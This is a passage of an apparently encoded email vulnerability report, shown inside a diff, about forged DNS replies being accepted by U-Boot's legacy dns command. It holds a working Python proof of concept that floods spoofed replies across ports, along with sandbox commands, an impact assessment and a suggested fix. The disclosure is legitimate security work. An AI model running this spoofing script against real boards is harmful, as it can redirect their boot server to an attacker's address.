-host sends one reply to a wrong port, then the real server answers: the rea=
-l address is stored (3 of 3).<br>- The other host sends to all ports before=
- the real server answers: the other host&#39;s address is stored (3 of 3).<=
-br>- The other host keeps sending to all ports and the real server answers =
-after 30 ms: the other host&#39;s address was stored in 3 of 6 runs.<br><br=
->The third case, to run next to the sandbox binary as root (it binds port 5=
-3):<br><br>import socket, struct, time<br><br>name =3D b&quot;\4boot\7examp=
-le\4test\0&quot;<br><br>def reply(tid, ip):<br>    return (tid + struct.pac=
-k(&quot;&gt;HHHHH&quot;, 0x8180, 1, 1, 0, 0)<br>            + name + struct=
-.pack(&quot;&gt;HH&quot;, 1, 1)<br>            + b&quot;\xc0\x0c&quot; + st=
-ruct.pack(&quot;&gt;HHIH&quot;, 1, 1, 60, 4)<br>            + socket.inet_a=
-ton(ip) + b&quot;\0&quot;)<br><br>dns =3D socket.socket(socket.AF_INET, soc=
-ket.SOCK_DGRAM)<br>dns.bind((&quot;127.0.0.53&quot;, 53))<br>other =3D sock=
-et.socket(socket.AF_INET, socket.SOCK_DGRAM)<br>other.bind((&quot;127.0.0.6=
-6&quot;, 4444))<br><br>print(&quot;ready&quot;, flush=3DTrue)<br>query, boa=
-rd =3D dns.recvfrom(2048)<br>for port in range(1024, 1024 + 0x4000):<br>   =
- other.sendto(reply(b&quot;\xbe\xef&quot;, &quot;203.0.113.66&quot;), (&quo=
-t;127.0.0.1&quot;, port))<br>    if port % 64 =3D=3D 0:<br>        time.sle=
-ep(0.002)<br>dns.sendto(reply(query[:2], &quot;192.0.2.10&quot;), board)<br=
-><br>And in the sandbox (u-boot -D):<br><br>setenv autoload no; setenv etha=
-ct host_lo; setenv ethrotate no<br>setenv ipaddr 127.0.0.1; setenv netmask =
-255.0.0.0<br>setenv serverip 127.0.0.1; setenv dnsip 127.0.0.53<br>dns boot=
-.example.test bootserver; printenv bootserver<br><br>It prints bootserver=
-=3D203.0.113.66.<br><br>Impact<br><br>I&#39;d call it medium. It needs CONF=
-IG_CMD_DNS on the legacy stack (37 defconfigs in rc5 set it without NET_LWI=
-P), a boot flow that uses the result, and somebody who can get UDP packets =
-to the board during the lookup. If images are signature checked, a wrong se=
-rver can&#39;t supply its own image. I only tested the sandbox, not a real =
-board.<br><br>Suggested fix<br><br>Ignore a reply unless the sender is net_=
-dns_server, the source port is 53 and the ID is the one that was sent, and =
-pick the ID and the port less predictably where the board has a random sour=
-ce. The three checks alone already stop a sender that can&#39;t fake the se=
-rver&#39;s address.<br><br>Tom, Jerome: I sent you this privately in Novemb=
-er with a patch. That patch was made with AI help, so please ignore it. The=
-re&#39;s no patch here for that reason.<br><br>Happy to test a fix.<br><br>=
-Reported by Dickson Wu (SEAL &amp; CertiK).<br><br>Best,<br>Dickson</div></=
-body></html>
-
---00000000000016c9060663c184cb--
+Thanks,
+Alexander
